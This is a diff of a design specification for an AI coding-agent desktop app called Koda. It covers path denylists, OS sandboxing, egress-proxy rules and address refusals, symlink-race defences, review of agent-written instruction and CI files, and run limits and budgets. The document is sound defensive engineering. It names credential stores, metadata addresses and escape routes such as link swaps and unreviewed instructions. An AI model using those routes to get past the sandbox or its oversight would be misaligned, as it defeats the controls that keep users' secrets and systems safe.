+anywhere inside a denied folder, is closed like the file itself; that includes objects of a clone
+which Git made as links to a denied repository. Koda looks for them before each command, in the walk
+that finds Git's names. Only when a file there has a name elsewhere does it walk the denied folders
+too. Locally it remembers the answer until the file gets another name. The rules for a Mac follow from
+the language of its profiles and are tested as text and by the macOS jobs.
+
+**A denied path that is not there yet (R5617).** A Mac closes it by its name. The sandbox of Linux
+closes only what exists, so an empty file or folder stands there while a command runs: for the local
+sandbox the library puts it there, on an agentless host the script of the command. The command can
+neither write nor replace it. What a person writes into it meanwhile stays where it is and is closed
+like every denied file. The last command that needs it takes it away again, unless somebody used it;
+its time of change (3 February 2001) tells it from an empty file of a person. Hidden folders above it
+(`~/.config`) are made as well. Below another folder that is not there yet nothing is put, because a
+command can want to make that folder itself. A program of the person that insists on making such a name
+new fails until the command has ended. Before this, Koda moved the new file of the person to another
+name, which every later command could read.
+
+**Where a denied link led stays closed (R5440).** A command can take a link away again and again, and
+what looks at the link in such a moment finds a plain file. So nothing may depend on one look:
+
+- Each command notes the links on the way to denied paths before it runs. The next command takes the
+  notes of all commands that are still there for the links themselves, closes both where they lead and
+  where the disk leads now, and holds the same links, because it can be the last one that ends. On an
+  agentless host the note is the file `ways` in the folder of the command, below `~/.koda/`, which no
+  sandboxed command can write. Commands of another desktop with the same account count too. The notes
+  go when the links are back. While one cannot be made again they stay, and the next connection tries
+  it again. On this computer and on a host with a Core the notes are in memory.
+- The desktop remembers every place that an entry of a host ever led to, for its own file tools and
+  for the next command. It reads the notes on the host as well, so a restart forgets nothing while a
+  command is still there. The places of an entry go when a person takes the entry from the list, and
+  all of them when the host is another machine (another host key). A new connection keeps them.
+- An entry can lead to 64 places. With more, a command is making links, and nobody knows which place is
+  the real one: every call on that host is then `guardrail.denied {reason: 'denylisted_path'}`.
+- A name that is such a link, or passes one, has no mount of its own on Linux, because that fails while
+  the link is away. What lies there instead is put aside.
+
+A place that an entry led to can be an ordinary folder which the person still needs, for example after
+the person changed the link. To open it again they take the entry from the list and add it again. For an
+entry that is built in, or after too many places, they start Koda again when the command has ended.
+Residual: closed are paths and the names that existed when the command began, so a denied file that
+another program replaces (Linux), or makes or links below a folder that is not there yet (Linux),
+while a command runs is open to that command. Content that a person moves or copies out of a denied
+path is no longer denied. A second name in a folder that is only readable, or of a file which this user
+or macOS keeps Koda from listing, is not looked for. After a crash of the Core that ran it, a command in the local sandbox
+leaves no note, so a link that it had away at that moment is not made again.
 
 `.env*` files inside roots are not denied; reading them asks (step 18). An `outputDir` or extra dir
 inside the denylist is refused when saved (L10).
@@ -1051,9 +1367,12 @@ inside the denylist is refused when saved (L10).
    below); re-resolve the opened handle's path (`/proc/self/fd/N` on Linux, `F_GETPATH` on macOS,
    `GetFinalPathNameByHandleW` on Windows) and also compare `dev`/`ino` of the handle with a fresh
    `lstat`; abort with `guardrail.scope_race` if the handle left scope or they differ. The handle
-   check catches a swapped parent directory, which an `lstat` comparison alone does not.
+   check catches a swapped parent directory, which an `lstat` comparison alone does not. The numbers
+   are compared exactly, because those of Windows can be over 2^53 and then round to one (R5416).
 5. Writes go to an `O_EXCL` temp file in the same directory, `fsync`, re-verify the directory
-   handle, then rename. A target with `st_nlink > 1` is replaced by rename, never written in place,
+   handle, then rename. At this last check the directory named by the path must still have
+   the open directory's device and inode. Resolving the path alone can miss a replacement at
+   the same name (R324). A target with `st_nlink > 1` is replaced by rename, never written in place,
    so the other link keeps its content. Directories are created one component at a time, each
    verified.
 6. Listing, search and recursive delete use `lstat` and never follow symlinks.
@@ -1065,24 +1384,42 @@ PowerShell `Workspace` (L08 §5.7) runs steps 1–6 on the host itself with the 
 
 ### 5.10 Process sandbox
 
+A reusable CLI process takes a fresh command inventory for each turn (R3182).
+Take the baseline after preparing the files it receives, before dispatch.
+Reconcile skill edits and finish the inventory on completion, cancellation or
+failure. Keep changed instructions and CI files behind the same review as a
+shell command. Only declared, authorized writable roots take part. Credential
+stores and the private bridge directory stay outside this inventory. A file
+inventory records observable changes and grants no sandbox guarantee.
+
+The CLI baseline in `sandbox_commands.instruction_before` also records one
+triple per root, in order. The key is `cli-root:` plus the same path digest
+used by the inventory. The value is the decimal device, inode and birth time
+in nanoseconds, separated by colons, or `absent`. The fingerprint is null.
+An older baseline or a shell command has only hexadecimal path keys.
+On local restart, a different physical root keeps the inventory pending.
+A live turn may create a missing output folder. An interrupted turn cannot
+establish ownership of a new folder that was absent at its baseline.
+A database replacement clears pending inventories (L02).
+
 **M3 floor (R109, Q6).** If the sandbox spike fails, M3 ships the fail-closed state below as is:
 `execute` is denied `sandbox_unavailable` on macOS and Linux until the user turns on
 `allowUnsandboxed` with the acknowledgement; Windows is unsandboxed by default. A sandbox that
 "mostly works" is not shipped.
 
-| Target                      | Mechanism                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | Network                                                                                                                                                                                                                                                                                                                                                                                                                                   | Security boundary                                                                                                                                                                                      |
-| --------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
-| macOS                       | `@anthropic-ai/sandbox-runtime` (Seatbelt)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             | only through the egress proxy (§5.11)                                                                                                                                                                                                                                                                                                                                                                                                     | yes (library is beta; labelled "best effort")                                                                                                                                                          |
-| Linux                       | `sandbox-runtime` (bubblewrap); needs `bwrap` and unprivileged user namespaces                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         | network namespace + egress proxy                                                                                                                                                                                                                                                                                                                                                                                                          | yes when available                                                                                                                                                                                     |
-| Windows                     | none by default; `sandbox-runtime` Windows (alpha) opt-in after a one-time elevated install                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | not enforced                                                                                                                                                                                                                                                                                                                                                                                                                              | **no** — labelled "Commands run with your full user rights"                                                                                                                                            |
-| SSH host, agentless (R70 3) | the host's own mechanism, detected per host by L24b's probe: bubblewrap with working unprivileged user namespaces on Linux, Seatbelt (`sandbox-exec`) on macOS. L24b §5.7 runs each `execute` inside it with this section's profile, built on the desktop for the host's paths and sent in the command's stdin script, always in its own network namespace. `~/.koda/` is denylisted (§5.9) except three paths bound into the sandboxed command: `~/.koda/bin/<sha256>/` and `~/.koda/runtime/` read-only, and that command's own `run/egress-<prc_id>.sock`. Windows hosts and hosts where the probe finds no working mechanism: none | through the desktop's egress proxy, relayed into the sandbox over the SSH connection (L24b §5.7). Where L24b reports the relay unavailable on that host, a sandboxed command has no network; a blocked connection raises the usual `egress` approval, and Allow once runs that one call with the host's network unconfined (bubblewrap `--share-net` for that call only; every other call keeps its own namespace), which the card states | **yes** when the mechanism is active ("Sandbox on {host}", best effort as the local rows); otherwise **no**: "No sandbox" card; tainted `execute` always asks, unattended `execute` asks as in step 22 |
-| SSH host, remote Core       | the host Core applies its own OS row above (Linux, macOS, Windows), with its own egress proxy                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          |                                                                                                                                                                                                                                                                                                                                                                                                                                           | as that row                                                                                                                                                                                            |
-| CLI runtimes                | per L05 §5.9 (whether Koda wraps the CLI is decided there)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             | per L05 §5.9                                                                                                                                                                                                                                                                                                                                                                                                                              | per L05 §5.9                                                                                                                                                                                           |
+| Target                      | Mechanism                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    | Network                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   | Security boundary                                                                                                                                                                                      |
+| --------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| macOS                       | `@anthropic-ai/sandbox-runtime` (Seatbelt)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   | only through the egress proxy (§5.11)                                                                                                                                                                                                                                                                                                                                                                                                                                                     | yes (library is beta; labelled "best effort")                                                                                                                                                          |
+| Linux                       | `sandbox-runtime` (bubblewrap); needs `bwrap` and unprivileged user namespaces                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               | network namespace + egress proxy                                                                                                                                                                                                                                                                                                                                                                                                                                                          | yes when available                                                                                                                                                                                     |
+| Windows                     | none by default; `sandbox-runtime` Windows (alpha) opt-in after a one-time elevated install                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  | not enforced                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | **no** — labelled "Commands run with your full user rights"                                                                                                                                            |
+| SSH host, agentless (R70 3) | the host's own mechanism, detected per host by L24b's probe: bubblewrap with working unprivileged user namespaces on Linux, Seatbelt (`sandbox-exec`) on macOS. L24b §5.7 runs each `execute` inside it with this section's profile, built on the desktop for the host's paths and sent in the command's stdin script, always in its own network namespace. `~/.koda/` is denylisted (§5.9) except three paths bound into the sandboxed command: `~/.koda/bin/<sha256>/` and `~/.koda/runtime/` read-only, and that command's own door (L24b §5.7). Windows hosts and hosts where the probe finds no working mechanism: none | through the desktop's egress proxy, relayed into the sandbox over the SSH connection (L24b §5.7). Where L24b reports the relay unavailable on that host, a sandboxed command has no network; a blocked connection on a Linux host raises an `egress` approval with the reason `host_network`, and Allow once runs that one call (R4799) with the host's network unconfined (bubblewrap `--share-net` for that call only; every other call keeps its own namespace), which the card states | **yes** when the mechanism is active ("Sandbox on {host}", best effort as the local rows); otherwise **no**: "No sandbox" card; tainted `execute` always asks, unattended `execute` asks as in step 22 |
+| SSH host, remote Core       | the host Core applies its own OS row above (Linux, macOS, Windows), with its own egress proxy                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           | as that row                                                                                                                                                                                            |
+| CLI runtimes                | per L05 §5.9 (whether Koda wraps the CLI is decided there)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   | per L05 §5.9                                                                                                                                                                                                                                                                                                                                                                                                                                                                              | per L05 §5.9                                                                                                                                                                                           |
 
 **Filesystem scope of a sandboxed process.** Write: the write roots of §5.9 (minus git internals)
 and the run temp dir. Read: the read roots of §5.9, the run temp dir, and **toolchain paths** —
-system directories (`/usr`, `/bin`, `/sbin`, `/lib*`, `/opt`, `/etc` minus the denylist,
-`/System`, `/Library` minus `~/Library/Keychains`, `/Applications`, `/nix/store`, Homebrew prefixes),
+system directories (`/usr`, `/bin`, `/sbin`, `/lib*`, `/dev`, `/etc` minus the denylist,
+`/System`, `/private/etc`, `/private/var/select`, `/Library` minus `~/Library/Keychains`, `/Applications`, `/nix/store`, Homebrew, MacPorts and hosted tool cache prefixes),
 user toolchain installs (`~/.local/bin`, `~/.nvm`, `~/.volta`, `~/.fnm`, `~/.bun`, `~/.deno`,
 `~/.pyenv`, `~/.rbenv`, `~/.rustup`, `~/.cargo/bin`, `~/go/bin`, `~/.sdkman`), the user's git
 configuration files (`~/.gitconfig`, `~/.config/git/`), and package caches (`~/.npm`,
@@ -1093,7 +1430,13 @@ neither are the directories outside the toolchain paths that hold other people's
 data where they exist: `/mnt`, `/media`, `/srv`, `/tmp`, `/var/tmp`, `/run/user`, `/Volumes`,
 `/Users/Shared` and the per-user temp roots (`/private/tmp`, `/private/var/tmp`,
 `/private/var/folders`) (adv-m3 guardrails #10). The sandbox library's own directory and its
-per-command bridge sockets under the temp root are read back. The user adds read paths with
+per-command bridge sockets under the temp root are read back by exact name. Deny reads from
+`/` by default, then allow these paths as literals, including those containing pattern characters.
+On macOS the shell and developer tools need the system selector and permission to read the
+`/var` symlink itself. Its `/private/var` target stays restricted. Linux retains the kernel
+interfaces that bubblewrap provides. Other mounts and directories
+such as `/var/lib`, `/data` and non-toolchain content of `/opt` remain outside the scope (R176).
+The user adds read paths with
 `guardrails.sandboxReadExtra`. The denylist applies inside every one of these.
 
 **Per-worktree package caches.** Shared caches are used by the user's own shells and IDE outside any
@@ -1104,40 +1447,97 @@ deleted with it, L20), exported through `npm_config_cache`, `PIP_CACHE_DIR`, `GO
 `PNPM_STORE_DIR` and `MAVEN_OPTS=-Dmaven.repo.local=…`; the shared caches stay readable as a
 fallback source where the tool supports one.
 
-**Instruction files.** The profile denies writes to the instruction-file list of §5.15 effect 2 and
-to `.github/workflows/**`, `.gitlab-ci.yml` and `.husky/**`, at the top of each write root and at
-any depth below it (`packages/x/CLAUDE.md`), unless the call carried an approved
-`persistent_instructions` reason (step 17), in which case those paths are writable for that one
-call. bubblewrap binds literal paths only, so on Linux the existing nested ones are bound
-read-only and a nested one a confined command creates is removed when it ends; Seatbelt refuses
-their creation by pattern (adv-m3 guardrails #10).
+**Instruction files and CI configuration.** A confined command may create, change and check out
+the instruction files in §5.15 effect 2, skill folders and manifests, `.github/workflows/**`,
+`.gitlab-ci.yml` and `.husky/**`. Koda preserves the files on disk. The pre-command decision still
+applies. Its approval cannot grant the Core permission to consume any resulting instructions.
+
+Match whole components under each write root using the host's directory
+separator (R3830). The inventory applies these rules on Windows too. A
+backslash in a POSIX filename is literal. Only the rule comparison uses
+slash-separated names. File keys and verified identities keep their original
+meaning.
+
+Before spawn and on exit, Koda inventories the write roots, run temp directory and overlay cache
+asynchronously. The walk has no entry cap and includes tracked files, hidden directories and
+dependencies. It never descends through a symlink. For a linked instruction it fingerprints a
+regular target verified inside these roots. It treats children of linked instruction directories
+as instructions when they appear in the real tree. Koda never follows an external instruction link
+to fingerprint its target.
+
+The private `sandbox_commands` journal saves the pre-command inventory until reconciliation.
+Until every overlapping scan finishes, Workspace readers also withhold new or changed regular
+files in those roots. Such a file can be the target of an instruction link even under an ordinary
+name. Unchanged ordinary files stay readable. After the orphan reaper, the Core
+reconciles unfinished scans before releasing those reads. Failure leaves the command pending.
+After a command with changes, one transaction records the changed files and requests one
+nonblocking `instructions.write` review (§5.8). The card shows the file count. It includes no
+command text, contents or paths. The Core clears the temporary inventory after reconciliation.
+
+An import or foreign restore closes the source machine's unfinished scans without visiting
+their paths (L02 §4.4). It retains recorded instruction fingerprints in quarantine and clears
+their approval links. A subsequent local command can submit the files for review.
+
+Workspace file reads, copies, listings, glob, search and project or skill loaders use this same
+gate. This includes ignore rules. An unreadable or unapproved `.gitignore` has no effect on
+listings or searches. Load it through the regular bounded reader and check both the path
+and the file identity. A hard link to a reviewed file only contributes rules for its approved
+bytes. A final symlink never grants read access. When the ripgrep adapter has a review
+gate, it disables automatic ignore discovery. The Core applies the workspace pattern
+subset to verified `.gitignore`, `.ignore` and `.rgignore` files under the search root.
+A path or file-identity match selects the latest published record, regardless of when
+earlier reviews were answered. Allow once permits the exact recorded SHA-256, including
+for a page read. Pending, denied, expired, cancelled or missing reviews keep that version in
+quarantine. Changing the bytes invalidates the grant. A later command can submit another version
+for review. CLI tools in the sandbox and host applications still see the files on disk.
 
 Fail closed: on macOS and Linux, if the sandbox cannot start, `execute` is denied
 (`sandbox_unavailable`, step 9) with a reason (`bwrap_missing`, `socat_missing`,
-`rg_missing`, `userns_restricted`, `seatbelt_failed`; message key `guardrails.sandbox.reason.<reason>`) until the user turns on `allowUnsandboxed` for that target (`unsandboxed_targets`, §2.4; Settings,
+`rg_missing`, `userns_restricted`, `helper_failed`, `seatbelt_failed`; message key `guardrails.sandbox.reason.<reason>`) until the user turns on `allowUnsandboxed` for that target (`unsandboxed_targets`, §2.4; Settings,
 local-only, default off; default on for the local Windows target, where no sandbox exists). On Ubuntu 23.10 and later, AppArmor restricts
 unprivileged user namespaces; the first time Koda meets `userns_restricted` it shows the
 `guardrails.sandbox.ubuntu_userns` message with the two fixes the packaging owner documents (L29:
 the AppArmor profile the `deb` installs, or the documented sysctl) and the option to continue
 without a sandbox.
 
+The executor uses the same verified target as the decision. An active sandbox always wins.
+When confinement is unavailable the executor requires an effective `allowUnsandboxed` for
+that target, including the local Windows default. A pending approval does not retain a
+revoked setting. Failure to launch a confined command never retries it without confinement.
+
+On Linux the launcher uses `exec` for the library's single bubblewrap invocation. The
+recorded group leader must be the sandbox supervisor. A separate waiting shell can exit
+while the supervisor still owns the output pipes. Stop and the kill switch both wait for
+process accounting to finish before the same target can execute again (L08 §5.6).
+
 The status comes from a probe, not from the library's dependency check (which sees binaries
 only): on Linux `bwrap` must start a user, PID and network namespace (`/bin/true` inside), the
 library's seccomp helper (`apply-seccomp`, which runs every confined command) must start its own
 nested user namespace inside them (`bwrap … -- <helper> /bin/true`; an AppArmor policy that admits
 bubblewrap but strips its children's capabilities, such as Ubuntu's `bwrap-userns-restrict`, refuses
-it: `userns_restricted`, since every confined command would fail), and
-`socat`, which bridges the namespace to the egress proxy, must exist, and ripgrep, which the library runs on Linux to expand deny patterns into concrete paths, must run (`rg_missing`). Koda does not rely on `rg` being on the user's PATH: it passes the library the ripgrep it ships (`@vscode/ripgrep`, unpacked from the asar in a packaged app) through the library's `ripgrep` config, and the probe runs that same command with `--version`, so probe and spawn use one binary; on macOS `sandbox-exec` must
-run a trivial profile. Until the probe has answered, the status is `unavailable`. The library
+it: `userns_restricted`, since every confined command would fail; when bubblewrap cannot start the
+helper's file at all the reason is `helper_failed`, because then the installation is damaged and no
+setting of the system helps, R5261). Where the kernel refuses, the probe asks once more with a copy of
+the same bubblewrap in `<data dir>/sandbox/` (R5671). That profile of Ubuntu 26.04 belongs to the path
+`/usr/bin/bwrap`; the copy keeps the profile of its parent, and the installed Koda has one that allows
+user namespaces (L29 §5.1). When both parts start with it, the status is `active` and the library gets the
+copy as its `bwrapPath`. A Koda without a profile gains nothing by it and stays `userns_restricted`. The
+copy is compared with the program of the system at each probe, so an update comes along, and it lies in the
+folder that every agent is denied. And
+`socat`, which bridges the namespace to the egress proxy, must exist, and ripgrep, which the library runs on Linux to expand deny patterns into concrete paths, must run (`rg_missing`). Koda does not rely on `rg` being on the user's PATH: it passes the library the ripgrep it ships (`@vscode/ripgrep`, unpacked from the asar in a packaged app) through the library's `ripgrep` config (the seccomp helper and the agent for Java programs the same way, as `seccomp.applyPath` and `javaAgentJarPath`, R5260), and the probe runs that same command with `--version`, so probe and spawn use one binary; on macOS `sandbox-exec` must
+run a trivial profile. Until the probe has answered, the status is `unavailable`, and a call of a run waits for the answer before it is decided (R5715). The library
 (`@anthropic-ai/sandbox-runtime`, evidence in `docs/testing/verify-log.md`) confines a command
 asynchronously, so confinement happens in L06's `ProcessSpawner` (`sandboxed: true` with the
 profile), and any failure there refuses the command (`sandbox_unavailable`), never runs it bare.
 The profile is built per command from the run's scope (the runner's roots, run temp dir and
 overlay cache; the gitdirs of the write roots, for a linked worktree its gitdir and the common dir
-that holds `config` and `hooks`; the step's approved `persistent_instructions`;
+that holds `config` and `hooks`;
 `guardrails.sandboxReadExtra`), with its own egress listener.
 Residual: the library keeps `/tmp/claude` writable for every confined command and shared between
-them; Koda points `TMPDIR`, `TMP` and `TEMP` at the run's own temp directory instead. The helper's
+them; Koda points `TMPDIR`, `TMP` and `TEMP` at the run's own temp directory instead. The `mktemp` of
+macOS looks at none of them when it gets no path, and its own folder belongs to every program of the
+person, so a confined command may not write there: the `shell` tool tells the model to give
+`mktemp "$TMPDIR/x.XXXXXX"` (R5670). The helper's
 directory is read-only in every profile (an install or checkout under the denied home would hide
 it). Koda does not fall back to the library's helper-less mode (`allowAllUnixSockets`) where the
 helper's namespace is refused: that mode keeps bubblewrap's filesystem and network namespaces but
@@ -1152,11 +1552,19 @@ rows (`sandbox_unavailable` with the reason L24b reports), until the user turns 
 acknowledgement below applies). The sandbox status of each host is shown in `guardrails.state.sandbox`
 and in the Hosts page.
 
+For a permission callback that will execute outside Koda confinement,
+set `details.noSandbox` to true on the command approval (R3271). Store
+this in the existing details array as the reserved `approval.flag.noSandbox`
+row. Keep the flag out of display rows. The pending card shows the localized
+warning once, even when the native sandbox is active. Show the complete warning above
+the answer options in compact mode even when other rows are hidden (R3279). Older cards and
+native calls still use the target status.
+
 Without an active sandbox (a Windows desktop without the opt-in, an agentless host without a working
 mechanism, L24b §5.7): read-only classification is off, tainted `execute` always asks (step 14),
 unattended `execute` asks as in step 22 (an `applies_unattended` rule applies only once the target
-is acknowledged, below), egress for shell is not enforced, and every `execute` approval card carries the "no sandbox"
-detail. **Acknowledgement**: turning `allowUnsandboxed` on (on any target: the switch only matters once
+is acknowledged, below), egress for shell is not enforced, and every `execute` approval card carries
+the "no sandbox" detail, whatever the reason of the question is (R4800). **Acknowledgement**: turning `allowUnsandboxed` on (on any target: the switch only matters once
 the sandbox is unavailable, and the acknowledgement must exist before then), and on a target
 without an active sandbox choosing `full-access` or creating an `applies_unattended` rule, requires
 a one-time acknowledgement (`unsandboxed_targets.ack_at` of that target) of the text
@@ -1166,13 +1574,19 @@ change Koda's own data, including these guardrails (§7). The acknowledgement an
 or the host's `hst_` id), each with its own `allow_unsandboxed`, `ack_at`, `ack_source` (`guardrails` or the `fac_…` id)
 and row MAC (§5.19); acknowledging the local Windows target says nothing about an agentless host, and
 the reverse. A CLI `full-access` acknowledgement (L05 §5.15, `ack_source = fac_…`) credits only the
-targets whose `koda_sandbox` row N it listed; it never acknowledges another target. Turning
+targets whose `koda_sandbox` row N it listed; it never acknowledges another target.
+When the submitted rows include this limitation, sign the target credit in the same
+transaction and preserve its effective `allow_unsandboxed` value (R2641). Turning
 `allowUnsandboxed` off is a narrowing and may be done from any principal that may change settings;
 turning it on, and acknowledging, only at `local-desktop`. Until a target is acknowledged, the
 effective mode of runs on it is capped at `auto-edit` and `applies_unattended` rules scoped to it
 are refused (`guardrail.unsandboxed_ack_required`).
 
 ### 5.11 Egress
+
+The rules below govern run commands. A sandboxed MCP server uses a separate
+credential on the same proxy and only the hosts in its consented configuration
+(L15 §5.4, R1420).
 
 - Sandboxed processes reach the network only through a Core-run HTTP/SOCKS proxy that allows the
   union of the default list, the hosts of the session repo's remotes, user entries of
@@ -1187,6 +1601,23 @@ are refused (`guardrail.unsandboxed_ack_required`).
   | `fetch-only`    | serves fixed content and makes no outbound request derived from the URL; does not accept uploads with credentials a command can carry (core3#6)                       | `pypi.org files.pythonhosted.org static.crates.io index.crates.io repo.maven.apache.org codeload.github.com objects.githubusercontent.com`                                                                 |
   | `write-capable` | accepts uploads, pushes or publishes (anyone's token works), fetches from other servers on request (a relay such as `proxy.golang.org`), or its capability is unknown | `registry.npmjs.org registry.yarnpkg.com crates.io rubygems.org github.com gitlab.com proxy.golang.org sum.golang.org`; the session repo's remotes; every user entry unless the user marks it `fetch-only` |
 
+- Apply repository entries only to the repository of the run's active,
+  reviewed checkout. Derive remote hosts from the same local or worktree
+  Git settings used for the review. Count supported HTTPS and SSH fetch
+  and push URLs. A filesystem path grants no network destination. Treat
+  remote hosts as `write-capable`, subject to `ask` rules. Recheck the
+  grant for each connection. A lost, revoked or mismatched checkout grants
+  no connection (R2364).
+- The proxy takes a plain HTTP request apart and sends it again, so each request of a connection is
+  judged by itself and no site receives the proxy credentials. `CONNECT` and SOCKS are raw tunnels to
+  the one host that was judged (R4510). A client has 10 s to say what it wants. After that both
+  sides of a tunnel may be silent for as long as they like, and a client that ends its side first
+  still gets the answer (R4840). The status line and the headers of an answer are the site's: a reason
+  that is no plain text is left out, and an answer that cannot be passed on (a number below 200, an
+  upgrade, a header with a control character) is a `502`. The proxy for a browser does the same (R5746).
+- A listener for a browser gives a proof that the browser uses it: an address below `.invalid` with a
+  random name, which it answers itself once and only for the credentials of that browser, without a
+  request to the network (L23 §5.1, R5224).
 - **Tainted or unattended runs** get only `fetch-only` hosts (plus user entries marked
   `fetch-only`). A `write-capable` host is reachable there only after an `egress` approval for that
   run. Attended, untainted runs get both classes. The classification is reviewed every release;
@@ -1200,7 +1631,10 @@ are refused (`guardrail.unsandboxed_ack_required`).
   (local-only) does. A native run raises its `egress` approvals (one per host per run) when the
   step's tool calls have ended, moves to `waiting_approval` and waits for the answers before the
   next model call; Allow once is the answered approval itself, which the proxy's policy reads for
-  that run and host (M3 N2).
+  that run and host (M3 N2). For several blocked hosts the driver asks one at a time.
+  The next host stays queued until the previous one is answered. The driver takes a request
+  only while running, after the card and state transition commit. A resumed drive handles any
+  remaining requests before its next model call (adv-m3 r2 N9).
 - **Local commands.** The proxy listens on one loopback port; each process group gets its own
   listener identity with a 128-bit random token, given only in that command's proxy variables
   (`HTTP_PROXY`, `HTTPS_PROXY` in both letter cases, `ALL_PROXY` as `socks5h://`, each with
@@ -1209,10 +1643,11 @@ are refused (`guardrail.unsandboxed_ack_required`).
   SOCKS authentication failure). On Linux the variables point at the bridge ports inside the
   command's network namespace, which forward to this port. Allowed hosts are resolved by the proxy
   and a private, carrier-grade NAT, loopback, link-local, metadata, multicast or reserved address,
-  an address of this host's own interfaces, and an IPv6 answer that carries such an IPv4 address
+  an address of this host's own interfaces, and an IPv6 answer (compressed or expanded) that carries such an IPv4 address
   (mapped, compatible, NAT64; 6to4 and Teredo always) are refused as by L03's SSRF guard
   (adv-m3 guardrails #11). Destination names are checked against the DNS grammar before the
-  policy sees them, and plain-HTTP forwarding sends the allowed authority as `Host`, never the
+  policy sees them, a name that ends in a number is read as an address, as a browser reads it
+  (`127.1`; R4854), and plain-HTTP forwarding sends the allowed authority as `Host`, never the
   client's (#20). Entries and `host` rules match like every host matcher (`*.example.com`; #21). The token is
   visible in the command line of the confined process to other processes of the same OS user
   (residual: those can reach the network without the sandbox anyway).
@@ -1232,15 +1667,17 @@ are refused (`guardrail.unsandboxed_ack_required`).
   the destination is resolved and the resolved IP is checked at connect time (private, link-local
   and metadata ranges refused as in L03's SSRF guard), Koda's own loopback ports are refused, and
   loopback ports L20 detected for the session's coding processes and hosts on the egress list are
-  let through. It proxies plain HTTP, `CONNECT` tunnels and WebSocket upgrades. A refused
-  connection is recorded as `egress.blocked` with `context: 'browser'`; page navigation decisions
-  stay L23's.
+  let through. Metadata, link-local and unspecified addresses stay refused even then, as in L03
+  §5.11 (R4521). It proxies plain HTTP, `CONNECT` tunnels and WebSocket upgrades. It sends each
+  plain request on its own connection, so that a site never sees the credentials of the listener. A
+  refused connection is recorded as `egress.blocked` with `context: 'browser'`, once for each host
+  and at most 200 times for each context (R4522); page navigation decisions stay L23's.
 - **Per-forward credentials on macOS hosts (L24b §5.7).** The same credential mechanism covers the
   TCP remote forward a macOS SSH host's Seatbelt sandbox uses to reach this proxy: each forward has
   its own token, given only in that command's proxy variables
   (`http://koda:<token>@127.0.0.1:<port>`), and a connection arriving on the forward without it is
-  refused (`egress.blocked`), so another user of the host cannot use the forward. On Linux hosts
-  the stream-local socket bound into the command's own network namespace needs no token.
+  refused, so another user of the host cannot use the forward. A command on a Linux host gets such a
+  token too, although nobody else can reach its door.
 
 ### 5.12 Loop limits
 
@@ -1254,13 +1691,25 @@ are refused (`guardrail.unsandboxed_ack_required`).
 | Consecutive failed tool calls                           | `consecutiveFailures` = 10 (3–50)                                                                                            | `limit` approval                                      |
 
 Wall time counts only time in `running`; time in `waiting_*`, `held` and `paused` does not count.
+When a steer closes a pending input, the clock resumes if the run returned to `running`.
+A stop leaves the clock stopped (L06 rows 16 and 17, adv-m3 r2 N7).
+For a `limit` approval, the private `subject_ref` holds `steps`, `wall_time` or
+`consecutive_failures`. Retry copies this cause. A fresh drive applies an unused `continue`
+to that counter only, granting another step or time allowance or resetting the failure streak.
+A model step started after the request consumes the grant. Older rows without a cause retain
+the original steps fallback. An unrecognized cause grants nothing (adv-m3 r2 N8).
 A run whose counters were never begun (a resume that skipped the seeding) takes no step and no
-call: it is refused rather than run without limits (adv-m3 guardrails #16).
+call. The adapter propagates a missing counter failure to the driver before admission,
+including parallel read groups (adv-m3 guardrails #16).
 The automation editor (L18) cannot set a value above `unattendedWallMinutes`. Limit approvals never
 create rules. Durations use the monotonic clock within a process and persisted start times across
 restarts.
 
 ### 5.13 Budgets
+
+R792. A duplication prepares one covered ticket for the new agent-day budget
+and the copied grant keys. Both owners sign inside the agent writer. Neither
+can commit independently.
 
 **Seeded rows and ranges** (the only place these numbers are defined):
 
@@ -1272,6 +1721,17 @@ restarts.
 
 `limit_tokens` range: 100,000–100,000,000. A per-agent row (`agent_id` set) overrides the default
 row of its scope for that agent. Setting or removing a budget is `local-only`.
+
+An out-of-run batch checks the workspace month and, when attributed, the agent day. Do not
+assign a synthetic run. A known next-call cost must fit the remaining allowance. When no usable
+rate is available, preserve the unknown cost and check for a period already at its limit. Local
+operations stay exempt (R327).
+
+The local period changes at the first instant of the next workspace day (L21 §5.6). On
+`power.resumed` the Core checks the current date, publishes one `budget.changed` for each
+applicable row if the date changed (month rows only when the month changed), and schedules
+the next midnight from the current clock. A wake before midnight also resets that timer.
+L06 §4.2 checks held runs independently on each pass, including at startup.
 
 **Basis.** `billable` counts money actually charged: `billedMicro` of L21 `spend` (the sum of
 `billed_micro`, L21 §2.1: API keys). `equivalent` counts `billedMicro + equivalentMicro` (the sum
@@ -1287,21 +1747,26 @@ same effect as crossing the money limit, for every next call of the run, priced 
 guardrails #25). Local models (source `local`) are bounded by steps and wall time only. The pre-call evaluation below treats such a model as unpriced. Runtimes that report no usage at all are bounded by L05 §5.9's duration cap.
 
 **Spend and attribution.** Spend comes from L21 `usage.spend` (which reads `usage_hourly` for day
